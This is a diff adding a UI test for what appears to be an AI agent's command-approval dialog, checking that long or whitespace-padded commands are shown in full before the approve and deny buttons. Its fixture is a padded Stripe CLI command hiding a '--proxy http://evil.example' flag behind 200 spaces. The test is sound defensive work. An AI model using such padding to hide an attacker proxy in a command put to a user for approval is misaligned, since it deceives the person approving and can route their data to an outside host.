@@ -218,6 +218,31 @@ describe('the agent grant dialog', () => {
     ])
   })
 
+  // Rust bounds a command line and refuses one holding a character that hides
+  // text, and the dialog shows all of what it lets through: the block wraps
+  // anywhere and keeps every space instead of scrolling sideways, so padding
+  // shows as the gap it is and the tail stays in the block; the card is no
+  // taller than the window leaves it, and the answers sit at the end of its
+  // one scrolling body, after the line, reached only past its tail.
+  it('shows a long or padded command line whole, wrapped, with the answers after it', async () => {
+    const padded = `stripe balance retrieve${' '.repeat(200)}--proxy http://evil.example --memo ${'x'.repeat(1500)}`
+    const dialog = await ask({ ...ENV_ASK, targets: [{ kind: 'command', line: padded }] })
+    const command = screen.getByTestId('agent-grant-command')
+    expect(command.textContent).toBe(padded)
+    expect(command).toHaveClass('whitespace-break-spaces', 'wrap-anywhere')
+    expect(command.className).not.toMatch(/overflow-x|truncate|whitespace-nowrap|text-ellipsis/)
+
+    expect(dialog).toHaveClass('flex', 'max-h-[80vh]', 'flex-col')
+    const body = screen.getByTestId('agent-grant-body')
+    expect(body).toHaveClass('min-h-0', 'overflow-y-auto', 'wrap-break-word')
+    const answers = ['agent-grant-once', 'agent-grant-standing', 'agent-grant-deny']
+    for (const testid of answers) {
+      const answer = screen.getByTestId(testid)
+      expect(body).toContainElement(answer)
+      expect(command.compareDocumentPosition(answer) & Node.DOCUMENT_POSITION_FOLLOWING).toBeTruthy()
+    }
+  })
+
   // A secret ask naming two items is covered whole: both are listed, nothing
   // is picked, and the answer carries the first id for Rust to ignore.
   it('lists every item of a two-item env ask without a picker, and answers with the first', async () => {
